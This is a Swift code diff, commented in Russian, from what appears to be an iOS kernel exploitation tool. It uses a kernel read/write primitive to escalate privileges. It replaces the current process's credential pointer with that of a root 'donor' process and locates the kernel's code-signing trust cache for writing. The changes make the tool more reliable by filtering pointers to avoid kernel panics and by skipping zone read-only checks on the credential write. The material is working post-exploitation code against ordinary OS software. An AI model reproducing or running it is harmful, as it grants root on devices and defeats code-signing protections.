@@ -134,6 +134,10 @@ enum KernelPrivilegeEscalation {
               let donorProcRO = readKernelPointer(donorProc + procROOffset, bits: bits) else {
             return (nil, "не прочитан proc_ro")
         }
+        guard isPlausibleObjectPointer(ownProcRO, bits: bits),
+              isPlausibleObjectPointer(donorProcRO, bits: bits) else {
+            return (nil, "proc_ro не похож на объект RO-зоны (граница страницы zone map)")
+        }
         guard let ownMatch = locateUcred(procRO: ownProcRO, bits: bits,
                                          expectedUID: UInt32(getuid())) else {
             return (nil, "ucred текущего процесса не подтверждён (uid \(getuid()))")
@@ -143,16 +147,20 @@ enum KernelPrivilegeEscalation {
             return (nil, "ucred донора \(donorName) (uid 0) не подтверждён")
         }
 
-        // Read-only защита (SPTM): не пишем в сегменты образа ядра, отображённые
-        // только для чтения; при попадании в такой сегмент запись отменяется.
+        // Read-only защита (SPTM): не пишем в RO-сегменты образов ядра (__TEXT,
+        // __DATA_CONST после constify и т.п.). RO-зону zone map (proc_ro, ucred)
+        // не отменяем: подмена p_ucred подтверждается getuid()==0 сразу после
+        // записи, поэтому для повышения прав проверяем только образы ядра.
         if let readOnly = KernelTrustCache.readOnlySegmentDescription(
             address: donorMatch.decoded + ucredRefOffset,
-            length: MemoryLayout<UInt64>.size) {
+            length: MemoryLayout<UInt64>.size,
+            includeZoneReadOnly: false) {
             return (nil, "поле cr_ref донора в read-only сегменте \(readOnly) — запись отменена")
         }
         if let readOnly = KernelTrustCache.readOnlySegmentDescription(
             address: ownProcRO + ownMatch.offset,
-            length: MemoryLayout<UInt64>.size) {
+            length: MemoryLayout<UInt64>.size,
+            includeZoneReadOnly: false) {
             return (nil, "proc_ro->p_ucred в read-only сегменте \(readOnly) — запись отменена")
         }
         DiagnosticsManager.shared.log(String(format:
@@ -259,6 +267,10 @@ enum KernelPrivilegeEscalation {
                 candidates.append(plain)
             }
             for decoded in candidates {
+                // Кандидат должен выглядеть началом объекта зоны: иначе чтение
+                // его полей может попасть в защитную/невыделенную страницу
+                // zone map и ядро паникует в zone_element_bounds_check.
+                guard isPlausibleObjectPointer(decoded, bits: bits) else { continue }
                 var uid: UInt32 = 0
                 guard read32(decoded + ucredUIDOffset, &uid), uid == expectedUID else { continue }
                 var rawLabel: UInt64 = 0
@@ -275,6 +287,20 @@ enum KernelPrivilegeEscalation {
     }
 
     // MARK: Kernel memory helpers
+
+    private static let kernelPageSize: UInt64 = 0x4000
+
+    /// Указатель на объект зоны из proc_ro: выровнен на 8, не на границе
+    /// 16-КиБ страницы, а читаемые поля ucred (до +0x80) не пересекают
+    /// границу страницы. Значения-границы zone map (например, база RO-подкарты)
+    /// тоже проходят проверку «похоже на указатель ядра», но чтение из
+    /// защитной страницы zone map через socket carrier валит ядро.
+    private static func isPlausibleObjectPointer(_ value: UInt64, bits: UInt32) -> Bool {
+        guard isKernelPointer(value, bits: bits), value & 7 == 0 else { return false }
+        let offset = value & (kernelPageSize - 1)
+        guard offset != 0 else { return false }
+        return offset + 0x80 <= kernelPageSize
+    }
 
     private static func read64(_ address: UInt64, _ value: inout UInt64) -> Bool {
         return RPJKrwKread(address, &value, MemoryLayout<UInt64>.size) == RPJKrwStatusOKValue()
@@ -442,6 +468,7 @@ enum KernelTrustCache {
     private static let headerSize = 24
     private static let cdhashLength = 20
     private static let entrySize = 24
+    private static let kernelPageSize: UInt64 = 0x4000
 
     /// Проверяет статус доверия бинарников без записи в ядро.
     static func checkTrust(binaries: [(name: String, path: String)]) -> TrustReport {
@@ -692,10 +719,20 @@ enum KernelTrustCache {
         return candidates
     }
 
-    // MARK: Read-only защита записи (SPTM / constified-сегменты)
+    // MARK: Read-only защита записи (SPTM / constified-сегменты и RO-зона)
 
     private static let imageIndexLock = NSLock()
     private static var cachedImageIndex: (kernelBase: UInt64, slide: UInt64, images: [KernelImage])?
+    private static var cachedSafeRanges: (kernelBase: UInt64, slide: UInt64, ranges: [Range<UInt64>])?
+    private static var cachedZoneRanges: (kernelBase: UInt64, slide: UInt64, ranges: ZoneMapRanges?)?
+
+    /// Диапазоны zone map, найденные в данных ядра (XNU zalloc.c, zone_info):
+    /// вся zone map и RO-подкарта, из которой выделяются proc_ro, ucred и другие
+    /// read-only объекты.
+    struct ZoneMapRanges {
+        let map: Range<UInt64>
+        let readOnly: Range<UInt64>
+    }
 
     /// Все образы fileset (ядро и встроенные кексты) с их сегментами и правами.
     /// Кэшируется на время сессии: ключ — адрес ядра и KASLR slide.
@@ -716,23 +753,212 @@ enum KernelTrustCache {
         return images
     }
 
-    /// Возвращает описание сегмента, если диапазон лежит в сегменте образа ядра,
-    /// отображённом только для чтения (__TEXT/__TEXT_EXEC/__DATA_CONST и т.п.).
-    /// nil означает: адрес в writable-сегменте или вне образов ядра (куча).
-    static func readOnlySegmentDescription(address: UInt64, length: Int) -> String? {
+    /// Объединённые рантайм-диапазоны сегментов всех загруженных образов fileset.
+    /// Эти адреса не принадлежат zone map, поэтому copy_validate не вызывает для
+    /// них zone_element_bounds_check, а сами страницы отображены.
+    private static func safeImageRanges() -> [Range<UInt64>] {
+        let base = RPJKrwKernelBase()
+        let slide = RPJKrwKernelSlide()
+        guard base != 0 else { return [] }
+        imageIndexLock.lock()
+        if let cached = cachedSafeRanges, cached.kernelBase == base, cached.slide == slide {
+            let ranges = cached.ranges
+            imageIndexLock.unlock()
+            return ranges
+        }
+        imageIndexLock.unlock()
+
+        var ignored: [String] = []
+        let images = allKernelImages(details: &ignored)
+        var ranges: [Range<UInt64>] = []
+        for image in images {
+            for segment in image.segments where segment.vmsize > 0 {
+                if let range = image.runtimeRange(of: segment) {
+                    ranges.append(range)
+                }
+            }
+        }
+        ranges.sort { $0.lowerBound < $1.lowerBound }
+        var merged: [Range<UInt64>] = []
+        for range in ranges {
+            if let last = merged.last, range.lowerBound <= last.upperBound {
+                if range.upperBound > last.upperBound {
+                    merged[merged.count - 1] = last.lowerBound..<range.upperBound
+                }
+            } else {
+                merged.append(range)
+            }
+        }
+        imageIndexLock.lock()
+        cachedSafeRanges = (base, slide, merged)
+        imageIndexLock.unlock()
+        return merged
+    }
+
+    /// Адрес и длина целиком лежат в одном сегменте загруженного образа ядра.
+    private static func liesInsideImageRange(_ address: UInt64, length: Int) -> Bool {
+        guard address != 0, length > 0 else { return false }
+        let end = address &+ UInt64(length)
+        guard end > address else { return false }
+        for range in safeImageRanges()
+        where address >= range.lowerBound && end <= range.upperBound {
+            return true
+        }
+        return false
+    }
+
+    /// Безопасно ли читать length байт по адресу через socket carrier Terminus.
+    /// Вне образов ядра адрес может лежать в zone map, где copyout вызывает
+    /// zone_element_bounds_check; чтение из защитной или невыделенной страницы
+    /// (нулевые метаданные, zm_index = 0) валит ядро. Поэтому вне образов
+    /// допускаем только адреса, похожие на начало объекта зоны: выравнивание 8,
+    /// не граница 16-КиБ страницы, чтение не пересекает границу страницы.
+    private static func isPlausibleZoneObjectAddress(_ address: UInt64, length: Int) -> Bool {
+        guard address != 0, length > 0, address & 7 == 0 else { return false }
+        let offset = address & (kernelPageSize - 1)
+        guard offset != 0 else { return false }
+        return offset + UInt64(length) <= kernelPageSize
+    }
+
+    private static func isSafeKernelRead(_ address: UInt64, length: Int) -> Bool {
+        if liesInsideImageRange(address, length: length) { return true }
+        return isPlausibleZoneObjectAddress(address, length: length)
+    }
+
+    /// Находит zone_info (XNU zalloc.c) в данных образа ядра: пару
+    /// zi_map_range (вся zone map, ZONE_MAP_VA_SIZE = 24 ГиБ) и следующую за ней
+    /// zi_ro_range (RO-подкарта). Сканируются только сегменты данных главного
+    /// образа ядра, то есть адреса вне zone map.
+    static func zoneMapRanges(details: inout [String]) -> ZoneMapRanges? {
+        let base = RPJKrwKernelBase()
+        let slide = RPJKrwKernelSlide()
+        guard base != 0 else { return nil }
+        imageIndexLock.lock()
+        if let cached = cachedZoneRanges, cached.kernelBase == base, cached.slide == slide {
+            let ranges = cached.ranges
+            imageIndexLock.unlock()
+            return ranges
+        }
+        imageIndexLock.unlock()
+
+        var found: ZoneMapRanges?
+        let images = allKernelImages(details: &details)
+        if let kernel = images.first(where: { $0.identifier == "com.apple.kernel" }) ?? images.first {
+            let wanted: Set<String> = ["__DATA_CONST", "__DATA", "__DATA_DIRTY", "__TEXT_CONST"]
+            let chunkSize: UInt64 = 512 * 1024
+            for segment in kernel.segments where wanted.contains(segment.name) {
+                let scanBytes = min(segment.vmsize, 4 * 1024 * 1024)
+                guard scanBytes >= 32, let range = kernel.runtimeRange(of: segment) else { continue }
+                var scanned: UInt64 = 0
+                while scanned + 32 <= scanBytes {
+                    let size = Int(min(chunkSize, scanBytes - scanned))
+                    guard size >= 32, let chunk = readBytes(range.lowerBound + scanned, size) else { break }
+                    if let result = findZoneRanges(in: chunk) {
+                        found = result
+                        break
+                    }
+                    scanned += UInt64(max(24, size - 24))
+                }
+                if found != nil { break }
+            }
+        }
+        if let found = found {
+            details.append(String(format: "zone map: 0x%llx–0x%llx, RO-зона: 0x%llx–0x%llx",
+                                  found.map.lowerBound, found.map.upperBound,
+                                  found.readOnly.lowerBound, found.readOnly.upperBound))
+        }
+        imageIndexLock.lock()
+        cachedZoneRanges = (base, slide, found)
+        imageIndexLock.unlock()
+        return found
+    }
+
+    /// Запоминает найденные диапазоны zone map из уже прочитанного куска данных
+    /// образа ядра (вызывается при сканировании данных trust cache — бесплатно).
+    private static func noteZoneRanges(in chunk: Data) {
+        let base = RPJKrwKernelBase()
+        let slide = RPJKrwKernelSlide()
+        guard base != 0 else { return }
+        imageIndexLock.lock()
+        let known = cachedZoneRanges != nil && cachedZoneRanges!.kernelBase == base &&
+            cachedZoneRanges!.slide == slide
+        imageIndexLock.unlock()
+        if known { return }
+        guard let found = findZoneRanges(in: chunk) else { return }
+        imageIndexLock.lock()
+        cachedZoneRanges = (base, slide, found)
+        imageIndexLock.unlock()
+    }
+
+    private static func findZoneRanges(in chunk: Data) -> ZoneMapRanges? {
+        let count = chunk.count
+        guard count >= 48 else { return nil }
+        let mapSizes: Set<UInt64> = [UInt64(24) << 30, UInt64(32) << 30,
+                                     UInt64(16) << 30, UInt64(8) << 30]
+        let pageMask = kernelPageSize - 1
+        return chunk.withUnsafeBytes { raw -> ZoneMapRanges? in
+            var offset = 0
+            while offset + 48 <= count {
+                let mapMin = raw.loadUnaligned(fromByteOffset: offset, as: UInt64.self).littleEndian
+                let mapMax = raw.loadUnaligned(fromByteOffset: offset + 8, as: UInt64.self).littleEndian
+                let roMin = raw.loadUnaligned(fromByteOffset: offset + 16, as: UInt64.self).littleEndian
+                let roMax = raw.loadUnaligned(fromByteOffset: offset + 24, as: UInt64.self).littleEndian
+                let metaMin = raw.loadUnaligned(fromByteOffset: offset + 32, as: UInt64.self).littleEndian
+                let metaMax = raw.loadUnaligned(fromByteOffset: offset + 40, as: UInt64.self).littleEndian
+                if mapMin != 0, mapMax > mapMin, (mapMin & pageMask) == 0,
+                   mapSizes.contains(mapMax - mapMin),
+                   roMin > mapMin, roMax > roMin, roMax <= mapMax,
+                   (roMin & pageMask) == 0, (roMax & pageMask) == 0,
+                   roMax - roMin >= (mapMax - mapMin) / 50,
+                   roMax - roMin <= (mapMax - mapMin) / 5,
+                   metaMin != 0, metaMax > metaMin, (metaMin & pageMask) == 0,
+                   metaMax - metaMin < (mapMax - mapMin) {
+                    return ZoneMapRanges(map: mapMin..<mapMax, readOnly: roMin..<roMax)
+                }
+                offset += 8
+            }
+            return nil
+        }
+    }
+
+    /// Возвращает описание read-only диапазона, если адрес лежит в сегменте
+    /// образа ядра, отображённом только для чтения (__TEXT/__TEXT_EXEC/
+    /// __DATA_CONST и т.п.), либо в RO-подкарте zone map (proc_ro, ucred).
+    /// nil означает: адрес в writable-сегменте или обычной зоне кучи.
+    static func readOnlySegmentDescription(address: UInt64, length: Int,
+                                           includeZoneReadOnly: Bool = true) -> String? {
         guard address != 0, length > 0 else { return nil }
         var details: [String] = []
         let images = allKernelImages(details: &details)
-        guard !images.isEmpty else { return nil }
-        return readOnlySegmentDescription(address: address, length: length, images: images)
+        if !images.isEmpty {
+            return readOnlySegmentDescription(address: address, length: length, images: images,
+                                              includeZoneReadOnly: includeZoneReadOnly)
+        }
+        if includeZoneReadOnly, let zone = zoneMapRanges(details: &details)?.readOnly {
+            let end = address &+ UInt64(length)
+            if end > address, address < zone.upperBound, end > zone.lowerBound {
+                return String(format: "zone map RO 0x%llx–0x%llx", zone.lowerBound, zone.upperBound)
+            }
+        }
+        return nil
     }
 
     private static func readOnlySegmentDescription(address: UInt64, length: Int,
-                                                   images: [KernelImage]) -> String? {
+                                                   images: [KernelImage],
+                                                   includeZoneReadOnly: Bool = true) -> String? {
         guard address != 0, length > 0 else { return nil }
         for image in images {
             if let segment = image.readOnlySegment(overlapping: address, length: length) {
                 return "\(image.identifier):\(segment)"
+            }
+        }
+        if includeZoneReadOnly, !images.isEmpty {
+            var ignored: [String] = []
+            if let zone = zoneMapRanges(details: &ignored)?.readOnly {
+                let end = address &+ UInt64(length)
+                if end > address, address < zone.upperBound, end > zone.lowerBound {
+                    return String(format: "zone map RO 0x%llx–0x%llx", zone.lowerBound, zone.upperBound)
+                }
             }
         }
         return nil
@@ -768,22 +994,27 @@ enum KernelTrustCache {
     struct ReadOnlyReport {
         let kernelReady: Bool
         let imagesCount: Int
+        let zoneMap: Range<UInt64>?
+        let zoneReadOnly: Range<UInt64>?
         let readOnlySegments: [ReadOnlySegmentInfo]
         let candidates: [ReadOnlyCandidateInfo]
         let error: String?
     }
 
     /// Снимок для экрана «Read-only»: какие сегменты образов ядра отображены
-    /// только для чтения и какие кандидаты trust cache доступны для записи.
+    /// только для чтения, какие кандидаты trust cache доступны для записи и
+    /// границы RO-подкарты zone map (если их удалось найти в данных ядра).
     static func readOnlyDiagnostics() -> ReadOnlyReport {
         guard RPJKrwIsReady() else {
-            return ReadOnlyReport(kernelReady: false, imagesCount: 0, readOnlySegments: [],
+            return ReadOnlyReport(kernelReady: false, imagesCount: 0,
+                                  zoneMap: nil, zoneReadOnly: nil, readOnlySegments: [],
                                   candidates: [], error: "сессия Terminus (Kernel R/W) не активна")
         }
         var details: [String] = []
         let images = allKernelImages(details: &details)
         guard !images.isEmpty else {
-            return ReadOnlyReport(kernelReady: true, imagesCount: 0, readOnlySegments: [],
+            return ReadOnlyReport(kernelReady: true, imagesCount: 0,
+                                  zoneMap: nil, zoneReadOnly: nil, readOnlySegments: [],
                                   candidates: [], error: "карта образов ядра недоступна")
         }
         var segments: [ReadOnlySegmentInfo] = []
@@ -794,6 +1025,8 @@ enum KernelTrustCache {
             }
         }
         segments.sort { $0.start < $1.start }
+        // Сначала поиск trust cache: он читает сегменты данных и попутно может
+        // найти zone_info, чтобы не сканировать ядро повторно.
         let candidates = discoverTrustCaches(details: &details, limit: 8).map { candidate in
             ReadOnlyCandidateInfo(address: candidate.header.address,
                                   source: candidate.source,
@@ -801,25 +1034,38 @@ enum KernelTrustCache {
                                       address: candidate.header.address,
                                       length: headerSize, images: images))
         }
+        let zones = zoneMapRanges(details: &details)
         return ReadOnlyReport(kernelReady: true, imagesCount: images.count,
+                              zoneMap: zones?.map, zoneReadOnly: zones?.readOnly,
                               readOnlySegments: segments, candidates: candidates, error: nil)
     }
 
     private static func resolveCandidate(address: UInt64, slide: UInt64) -> Header? {
         let runtime = address &+ slide
         if let header = validateHeader(at: runtime) { return header }
-        if let header = validateHeader(at: address) { return header }
-        if let raw = readU64(runtime), isKernelPointer(raw) {
-            if let header = validateHeader(at: raw) { return header }
-        }
-        if let raw = readU64(address), isKernelPointer(raw) {
-            if let header = validateHeader(at: raw) { return header }
-        }
+        if liesInsideImageRange(address, length: headerSize),
+           let header = validateHeader(at: address) { return header }
+        if let raw = readU64Safe(runtime), isKernelPointer(raw),
+           let header = validateHeader(at: raw) { return header }
+        if liesInsideImageRange(address, length: 8),
+           let raw = readU64Safe(address), isKernelPointer(raw),
+           let header = validateHeader(at: raw) { return header }
         return nil
+    }
+
+    private static func readU64Safe(_ address: UInt64) -> UInt64? {
+        guard isSafeKernelRead(address, length: 8) else { return nil }
+        return readU64(address)
     }
 
     private static func validateHeader(at address: UInt64) -> Header? {
         guard address != 0, isKernelPointer(address) else { return nil }
+        // Чтение только по безопасному адресу: внутри образа ядра либо в
+        // правдоподобном начале объекта зоны (выравнивание 8, не граница
+        // страницы, чтение не пересекает границу 16-КиБ страницы). Значения в
+        // данных ядра вроде границ zone map иначе валят ядро в copy_validate →
+        // zone_element_bounds_check.
+        guard isSafeKernelRead(address, length: headerSize) else { return nil }
         guard let data = readBytes(address, headerSize) else { return nil }
         guard let version = le32(data, 0), let count = le32(data, 4) else { return nil }
         guard version == 1 else { return nil }
@@ -830,9 +1076,16 @@ enum KernelTrustCache {
         let total = UInt64(headerSize) + UInt64(count) * UInt64(entrySize)
         guard total <= 16 * 1024 * 1024 else { return nil }
         // Выборочная проверка записей: cdhash не нулевой, flags правдоподобны.
+        // Читаем только те записи, чьё чтение безопасно: внутри образа ядра
+        // или в той же странице, что и заголовок (не пересекая её границу).
+        let headerPage = address & ~(kernelPageSize - 1)
         let sampleIndices: [UInt32] = count > 2 ? [0, count / 2, count - 1] : [0]
         for index in sampleIndices {
             let entryAddr = address + UInt64(headerSize) + UInt64(index) * UInt64(entrySize)
+            let samePage = (entryAddr & ~(kernelPageSize - 1)) == headerPage
+            let sampleSafe = liesInsideImageRange(entryAddr, length: entrySize) ||
+                (samePage && isPlausibleZoneObjectAddress(entryAddr, entrySize))
+            guard sampleSafe else { continue }
             guard let entry = readBytes(entryAddr, entrySize) else { return nil }
             let cdhash = [UInt8](entry.prefix(cdhashLength))
             guard cdhash.contains(where: { $0 != 0 }), !cdhash.allSatisfy({ $0 == 0xFF }) else { return nil }
@@ -1177,6 +1430,7 @@ enum KernelTrustCache {
                 while scanned < scanBytes, candidatePointers.count <= 1024 {
                     let size = Int(min(UInt64(chunkSize), scanBytes - scanned))
                     guard let chunk = KernelTrustCache.readBytes(runtimeSegment + scanned, size) else { break }
+                    KernelTrustCache.noteZoneRanges(in: chunk)
                     let words = size / 8
                     for word in 0..<words {
                         guard let raw = KernelTrustCache.le64(chunk, word * 8) else { continue }
@@ -1187,13 +1441,31 @@ enum KernelTrustCache {
                     }
                     scanned += UInt64(size)
                 }
-                for pointer in candidatePointers.prefix(1024) {
+                // Сначала кандидаты внутри образов ядра (чтение по ним безопасно
+                // всегда), затем адреса в куче, прошедшие фильтр безопасного
+                // чтения. Значения-границы zone map (page-aligned) пропускаются:
+                // чтение из защитной страницы валит ядро.
+                let ordered = candidatePointers.sorted { lhs, rhs in
+                    let l = KernelTrustCache.liesInsideImageRange(lhs, length: KernelTrustCache.headerSize)
+                    let r = KernelTrustCache.liesInsideImageRange(rhs, length: KernelTrustCache.headerSize)
+                    if l != r { return l }
+                    return lhs < rhs
+                }
+                var skipped = 0
+                for pointer in ordered.prefix(1024) {
+                    guard KernelTrustCache.isSafeKernelRead(pointer, length: KernelTrustCache.headerSize) else {
+                        skipped += 1
+                        continue
+                    }
                     if let header = KernelTrustCache.validateHeader(at: pointer),
                        seen.insert(header.address).inserted {
                         details.append("\(identifier): указатель на trust cache в сегменте \(segment.name)")
                         headers.append(header)
                         if headers.count >= 16 { return headers }
                     }
+                }
+                if skipped > 0 {
+                    details.append("\(identifier): пропущено небезопасных указателей: \(skipped)")
                 }
             }
             return headers
